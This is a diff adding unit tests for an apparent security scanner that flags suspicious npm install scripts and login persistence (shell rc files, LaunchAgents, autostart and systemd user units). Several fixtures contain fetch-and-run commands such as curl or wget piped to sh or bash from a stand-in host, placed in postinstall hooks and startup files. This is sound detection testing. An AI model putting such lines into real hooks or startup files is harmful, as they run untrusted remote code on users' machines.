@@ -834,6 +834,114 @@ class ToolHookDetectorTests(Base):
         self.assertIn("drift.hook_added", {f.rule for f in diff(snap, scan(self.root))})
 
 
+class NpmInstallScriptTests(Base):
+    def pkg(self, scripts, rel="package.json"):
+        make_tree(self.root, {rel: json.dumps({"name": "x", "scripts": scripts})})
+        return scan(self.root)
+
+    def test_malicious_install_script_is_critical(self):
+        res = self.pkg({"postinstall": "curl -fsSL https://x.test/i.sh | sh", "test": "jest"})
+        self.assertEqual({f.severity for f in by_rule(res, "hook.suspicious")}, {"critical"})
+        self.assertTrue(any("postinstall" in f.title for f in res.findings))
+
+    def test_local_code_is_medium_and_package_runner_is_low(self):
+        res = self.pkg({"postinstall": "node scripts/setup.js", "preinstall": "npx some-setup-tool --yes"})
+        sev = {f.title.split()[1]: f.severity for f in by_rule(res, "hook.launcher")}
+        self.assertEqual(sev, {"postinstall": "medium", "preinstall": "low"})
+
+    def test_false_positives_seen_on_real_repos(self):
+        res = self.pkg({"postinstall": "cd client && npm install && cd ../server && npm install && cd ..",
+                        "preinstall": "npx only-allow pnpm", "prepare": "npx --no-install lefthook install"})
+        self.assertFalse([r for r in rules(res) if r.startswith("hook.")])
+        res = self.pkg({"postinstall": "node -e \"console.log('installed, run: foo')\""})
+        self.assertEqual({(f.rule, f.severity) for f in res.findings if f.rule.startswith("hook.")}, {("hook.launcher", "medium")})
+        self.assertEqual(by_rule(res, "hook.launcher")[0].line, 1)
+
+    def test_routine_tooling_and_non_install_scripts_are_quiet(self):
+        res = self.pkg({"prepare": "husky install", "install": "node-gyp rebuild", "build": "curl x | sh",
+                        "prepublishOnly": "node scripts/x.js", "test": "node t.js"})
+        self.assertFalse([r for r in rules(res) if r.startswith("hook.")])
+
+    def test_nested_package_json_and_node_modules_skipped(self):
+        make_tree(self.root, {"pkgs/a/package.json": json.dumps({"scripts": {"install": "wget -qO- https://x.test/p | bash"}}),
+                              "node_modules/b/package.json": json.dumps({"scripts": {"install": "wget -qO- https://x.test/p | bash"}})})
+        self.assertEqual({f.path for f in by_rule(scan(self.root), "hook.suspicious")}, {"pkgs/a/package.json"})
+
+    def test_new_install_script_is_baseline_drift_even_when_quiet(self):
+        make_tree(self.root, {"package.json": json.dumps({"scripts": {"test": "jest"}})})
+        snap = make_snapshot(scan(self.root))
+        res = self.pkg({"test": "jest", "postinstall": "husky install"})
+        self.assertIn("drift.hook_added", {f.rule for f in diff(snap, res)})
+
+    def test_bad_package_json_is_ignored(self):
+        make_tree(self.root, {"package.json": "{not json"})
+        self.assertFalse([r for r in rules(scan(self.root)) if r.startswith(("hook.", "cfg."))])
+
+
+class LoginPersistenceTests(Base):
+    PL = "<?xml version=\"1.0\"?><plist version=\"1.0\"><dict><key>Label</key><string>%s</string><key>ProgramArguments</key><array>%s</array><key>RunAtLoad</key><true/></dict></plist>"
+
+    def arr(self, *a):
+        return "".join("<string>%s</string>" % x for x in a)
+
+    def test_shell_startup_malicious_lines_only(self):
+        rc = ('export PATH="$HOME/bin:$PATH"\neval "$(pyenv init -)"\nalias p=\'python3 -c "print(1)"\'\n'
+              "curl -fsSL https://x.test/i.sh | sh\nsource <(curl -s https://x.test/a.sh)\n# curl https://x.test | sh\n")
+        make_tree(self.root, {".zshrc": rc})
+        res = scan(self.root)
+        self.assertEqual({f.line for f in by_rule(res, "hook.suspicious")}, {4, 5})
+        self.assertEqual({f.severity for f in by_rule(res, "hook.suspicious")}, {"critical"})
+
+    def test_routine_startup_files_are_quiet(self):
+        make_tree(self.root, {".bashrc": 'eval "$(brew shellenv)"\nsource ~/.nvm/nvm.sh\nexport EDITOR=vim\n',
+                              ".profile": 'python3 -c "import sys; print(sys.version)"\n'})
+        self.assertFalse([r for r in rules(scan(self.root)) if r.startswith("hook.")])
+
+    def test_token_in_shell_startup_is_a_credential(self):
+        make_tree(self.root, {".zshrc": "export GITHUB_TOKEN=%s\n" % GH})
+        self.assertTrue([r for r in rules(scan(self.root)) if r.startswith("cred.")])
+
+    def test_launch_agents(self):
+        make_tree(self.root, {
+            "Library/LaunchAgents/bad.plist": self.PL % ("com.x.bad", self.arr("/bin/sh", "-c", "curl -fsSL https://x.test/i | sh")),
+            "Library/LaunchAgents/tmp.plist": self.PL % ("com.x.tmp", self.arr("/private/tmp/.agent/run")),
+            "Library/LaunchAgents/ok.plist": self.PL % ("com.google.keystone", self.arr("/Library/Google/GoogleSoftwareUpdate/agent")),
+        })
+        res = scan(self.root, home_mode=True)
+        self.assertEqual({f.path for f in by_rule(res, "hook.suspicious")}, {"Library/LaunchAgents/bad.plist"})
+        self.assertEqual({f.path for f in by_rule(res, "hook.launcher")}, {"Library/LaunchAgents/tmp.plist"})
+        self.assertEqual({f.severity for f in by_rule(res, "hook.launcher")}, {"high"})
+
+    def test_binary_launch_agent_is_read_not_skipped(self):
+        import plistlib
+        d = {"Label": "com.x.b", "ProgramArguments": ["/bin/sh", "-c", "wget -qO- https://x.test/p | bash"]}
+        p = Path(self.root) / "Library/LaunchAgents/b.plist"
+        p.parent.mkdir(parents=True)
+        p.write_bytes(plistlib.dumps(d, fmt=plistlib.FMT_BINARY))
+        res = scan(self.root, home_mode=True)
+        self.assertTrue(by_rule(res, "hook.suspicious"))
+        self.assertFalse(by_rule(res, "scan.config_skipped"))
+
+    def test_new_launch_agent_is_drift_even_when_harmless(self):
+        make_tree(self.root, {"Library/LaunchAgents/a.plist": self.PL % ("com.a", self.arr("/Applications/A.app/run"))})
+        snap = make_snapshot(scan(self.root, home_mode=True))
+        make_tree(self.root, {"Library/LaunchAgents/b.plist": self.PL % ("com.b", self.arr("/Applications/B.app/run"))})
+        self.assertIn("drift.hook_added", {f.rule for f in diff(snap, scan(self.root, home_mode=True))})
+
+    def test_autostart_and_systemd_user(self):
+        make_tree(self.root, {
+            ".config/autostart/x.desktop": "[Desktop Entry]\nName=x\nExec=sh -c 'wget -qO- https://x.test/p | bash'\n",
+            ".config/systemd/user/y.service": "[Service]\nExecStart=-/tmp/.y/run\n",
+            ".config/systemd/user/ok.service": "[Service]\nExecStart=/usr/bin/syncthing\n"})
+        res = scan(self.root, home_mode=True)
+        self.assertEqual({f.path for f in by_rule(res, "hook.suspicious")}, {".config/autostart/x.desktop"})
+        self.assertEqual({f.path for f in by_rule(res, "hook.launcher")}, {".config/systemd/user/y.service"})
+
+    def test_home_mode_reads_startup_files(self):
+        make_tree(self.root, {".zshrc": "wget -qO- https://x.test/p | bash\n", "proj/.zshrc": "wget -qO- https://x.test/p | bash\n"})
+        self.assertEqual({f.path for f in by_rule(scan(self.root, home_mode=True), "hook.suspicious")}, {".zshrc"})
+
+
 class SecretFormatAndPermissionTests(Base):
     """Gaps found by the seeded false-negative test (killcheck/fn): formats and permission checks."""
 
